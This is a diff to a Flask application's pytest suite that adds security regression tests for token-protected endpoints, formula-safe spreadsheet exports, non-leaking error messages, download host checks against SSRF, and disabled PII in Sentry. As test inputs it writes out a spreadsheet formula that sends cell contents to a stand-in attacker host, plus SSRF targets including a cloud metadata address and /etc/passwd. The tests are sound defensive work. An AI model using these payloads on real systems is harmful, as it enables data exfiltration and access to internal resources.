@@ -1,13 +1,25 @@
+import importlib
 import io
 import sys
 import threading
+from unittest import mock
 
 import pytest
 from flask import url_for
+from openpyxl import load_workbook
 
 from cache_registry.api.commands import stdout_redirect
+from cache_registry.app import create_app
 from cache_registry.sync.utils import _get_model
 from instance.settings import FGAS
+
+from testsuite import factories
+from testsuite.conftest import TEST_CONFIG
+
+# The package re-exports the `stocks` click command, which shadows the module.
+stocks = importlib.import_module("cache_registry.sync.commands.stocks")
+
+FORMULA = '=HYPERLINK("http://evil.example/?"&A1,"click")'
 
 
 @pytest.mark.parametrize(
@@ -19,6 +31,8 @@ from instance.settings import FGAS
         ("misc.export-user-list-json", {"domain": FGAS}),
         ("misc.settings", {}),
         ("misc.crashme", {}),
+        ("misc.log-check_sync", {"domain": FGAS}),
+        ("healthz", {}),
     ],
 )
 def test_endpoints_require_token(anonymous_client, endpoint, kwargs):
@@ -26,12 +40,12 @@ def test_endpoints_require_token(anonymous_client, endpoint, kwargs):
     assert resp.status_code == 401
 
 
-def test_check_sync_stays_public(anonymous_client):
-    # Used by monitoring; only returns "success"/"failed".
-    resp = anonymous_client.get(
-        url_for("misc.log-check_sync", domain=FGAS), expect_errors=True
-    )
-    assert resp.status_code != 401
+def test_healthz_with_token(client):
+    assert client.get(url_for("healthz")).json == {"status": "ok"}
+
+
+def test_debug_noneu_endpoint_removed(client):
+    assert client.get("/sync/fgases_debug_noneu", expect_errors=True).status_code == 404
 
 
 def test_empty_api_token_rejects_everything(app, anonymous_client):
@@ -78,3 +92,105 @@ def test_stdout_redirect_is_per_thread():
     assert captured_other.getvalue() == "other thread\n"
     # Output outside a redirect goes to the real stream again.
     assert sys.stdout._target() is not mine
+
+
+def _xlsx_rows(resp):
+    wb = load_workbook(io.BytesIO(resp.body))
+    return list(wb.worksheets[0].rows)
+
+
+def test_company_export_keeps_formulas_as_text(client):
+    undertaking = factories.UndertakingFactory(name=FORMULA)
+    resp = client.get(url_for("misc.export-company-list", domain=undertaking.domain))
+    cell = _xlsx_rows(resp)[1][2]
+    assert cell.value == FORMULA
+    assert cell.data_type == "s"
+
+
+def test_user_export_keeps_formulas_as_text(client):
+    undertaking = factories.UndertakingFactory(domain=FGAS)
+    user = factories.UserFactory(username="u1", first_name=FORMULA, email="@SUM(1)")
+    undertaking.contact_persons.append(user)
+    resp = client.get(url_for("misc.export-user-list", domain=FGAS))
+    row = _xlsx_rows(resp)[1]
+    assert row[3].value == FORMULA and row[3].data_type == "s"
+    assert row[5].value == "@SUM(1)" and row[5].data_type == "s"
+
+
+def test_sync_errors_do_not_leak_exception_details(client, app):
+    app.config["STOCKS_API_URL"] = "http://internal.example/secret-path"
+    with mock.patch.object(
+        stocks.requests, "get", side_effect=RuntimeError("secret-path details")
+    ):
+        resp = client.get(url_for("api.sync-stocks"))
+    assert resp.json["success"] is False
+    assert "secret-path" not in resp.json["message"]
+    assert "RuntimeError" not in resp.json["message"]
+
+
+def _response(status=200, content=b"", location=None):
+    resp = mock.Mock(status_code=status, content=content, headers={})
+    resp.is_redirect = location is not None
+    if location:
+        resp.headers["Location"] = location
+    return resp
+
+
+API_URL = "https://stocks.example/api?x=1"
+
+
+@pytest.mark.parametrize(
+    "href",
+    [
+        "http://127.0.0.1/admin",
+        "http://169.254.169.254/latest/meta-data/",
+        "file:///etc/passwd",
+        "https://stocks.example.evil.test/data.zip",
+    ],
+)
+def test_stock_download_rejects_other_hosts(app, href):
+    with mock.patch.object(stocks.requests, "get") as get:
+        with pytest.raises(ValueError):
+            stocks.download_stocks_file(API_URL, href, True)
+    get.assert_not_called()
+
+
+def test_stock_download_allows_api_host_and_relative_links(app):
+    with mock.patch.object(
+        stocks.requests, "get", return_value=_response(content=b"zip")
+    ) as get:
+        assert stocks.download_stocks_file(API_URL, "/files/data.zip", True) == b"zip"
+    assert get.call_args.args[0] == "https://stocks.example/files/data.zip"
+    assert get.call_args.kwargs["allow_redirects"] is False
+
+
+def test_stock_download_checks_redirect_targets(app):
+    with mock.patch.object(
+        stocks.requests,
+        "get",
+        return_value=_response(302, location="http://10.0.0.5/internal"),
+    ) as get:
+        with pytest.raises(ValueError):
+            stocks.download_stocks_file(API_URL, "/files/data.zip", True)
+    assert get.call_count == 1
+
+
+def test_stock_download_extra_hosts(app):
+    app.config["STOCKS_DOWNLOAD_HOSTS"] = "files.example, cdn.example"
+    with mock.patch.object(
+        stocks.requests, "get", return_value=_response(content=b"zip")
+    ):
+        url = "https://cdn.example/data.zip"
+        assert stocks.download_stocks_file(API_URL, url, True) == b"zip"
+
+
+def test_sentry_does_not_send_pii():
+    with mock.patch("sentry_sdk.init") as init:
+        create_app(dict(TEST_CONFIG, SENTRY_DSN="https://key@sentry.example/1"))
+    assert init.call_args.kwargs["send_default_pii"] is False
+
+
+def test_entrypoint_never_starts_debug_server():
+    with open("docker-entrypoint.sh") as f:
+        entrypoint = f.read()
+    assert "flask run" not in entrypoint
